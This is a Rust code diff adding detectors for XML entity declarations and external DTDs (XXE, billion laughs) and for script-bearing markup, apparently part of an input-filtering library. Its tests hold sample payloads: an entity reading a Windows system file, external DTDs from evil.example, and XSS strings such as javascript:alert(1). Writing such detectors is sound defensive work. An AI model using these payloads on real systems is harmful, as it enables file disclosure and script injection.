@@ -272,6 +272,30 @@ pub fn bare_system_folder(path: &[u8]) -> bool {
     FOLDERS.iter().any(|folder| folder.as_bytes().eq_ignore_ascii_case(path))
 }
 
+/// Whether an XML document declares entities, or takes its DTD from an
+/// address other than the W3C's. Either lets the parser fetch files or
+/// addresses (`<!ENTITY x SYSTEM "file:///etc/passwd">`, an external DTD with
+/// more of them) or expand without end (the billion laughs). The parser the
+/// original uses reports only external entities whose address it can parse.
+pub fn xml_declarations(markup: &[u8]) -> bool {
+    static DECLARES: LazyLock<Single> = LazyLock::new(|| {
+        Single::new(r#"(?i)<!ENTITY\s|<!DOCTYPE\s+[^\s\[>]+\s+(?:SYSTEM\s+|PUBLIC\s+(?:"[^"]*"|'[^']*')\s+)(?!["']https?://www\.w3\.org/)["']"#)
+            .expect("built-in expression compiles")
+    });
+    markup.windows(2).any(|w| w == b"<!") && DECLARES.has_match(markup)
+}
+
+/// Whether markup carries script: an event handler attribute, a `javascript:`
+/// address or a script element. Read as XML, such markup is split into its
+/// attribute values and loses what makes it an attack, so it is judged whole as
+/// well, as markup with a known HTML tag already is.
+pub fn markup_with_script(markup: &[u8]) -> bool {
+    static SCRIPT: LazyLock<Single> = LazyLock::new(|| {
+        Single::new(r#"(?i)[\s/"']on[a-z]{3,}\s*=|javascript\s*:|<script[\s>/]"#).expect("built-in expression compiles")
+    });
+    SCRIPT.has_match(markup)
+}
+
 /// Whether a value looks like a random token: long, made only of the
 /// characters of base64 and its URL-safe form, with letters of both cases and
 /// digits mixed as chance mixes them. Text, and attacks, are made of words.
@@ -398,6 +422,36 @@ mod tests {
     fn bare_folders() {
         assert!(bare_system_folder(b"/var") && bare_system_folder(b"/ETC/"));
         assert!(!bare_system_folder(b"/var/log/auth.log") && !bare_system_folder(b"/etc/passwd") && !bare_system_folder(b"/variants"));
+    }
+
+    #[test]
+    fn xml_that_declares() {
+        for markup in [
+            "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY x SYSTEM \"file:///C:\\Windows\\win.ini\">]><r>&x;</r>",
+            "<!DOCTYPE lolz [<!ENTITY lol \"lol\"><!ENTITY lol2 \"&lol;&lol;\">]><lolz>&lol2;</lolz>",
+            "<!DOCTYPE data SYSTEM \"http://evil.example/x.dtd\"><data>&send;</data>",
+            "<!DOCTYPE d PUBLIC \"-//X//EN\" 'http://evil.example/x.dtd'><d/>",
+        ] {
+            assert!(xml_declarations(markup.as_bytes()), "{markup}");
+        }
+        for markup in [
+            "<?xml version=\"1.0\"?><order><id>7</id></order>",
+            "<!DOCTYPE svg PUBLIC \"-//W3C//DTD SVG 1.1//EN\" \"http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd\"><svg/>",
+            "<!DOCTYPE html><html><body>x</body></html>",
+            "<note>an ENTITY is a word</note>",
+        ] {
+            assert!(!xml_declarations(markup.as_bytes()), "{markup}");
+        }
+    }
+
+    #[test]
+    fn markup_carrying_script() {
+        for markup in ["<bgsound ondrag=\"confirm(1)\">", "<a69/onclick=[1].findIndex(alert)>", "<x href='javascript:alert(1)'>", "<y><script>alert(1)</script></y>"] {
+            assert!(markup_with_script(markup.as_bytes()), "{markup}");
+        }
+        for markup in ["<order><online>yes</online></order>", "<p>Read the description</p>", "<item name=\"one\"/>"] {
+            assert!(!markup_with_script(markup.as_bytes()), "{markup}");
+        }
     }
 
     #[test]
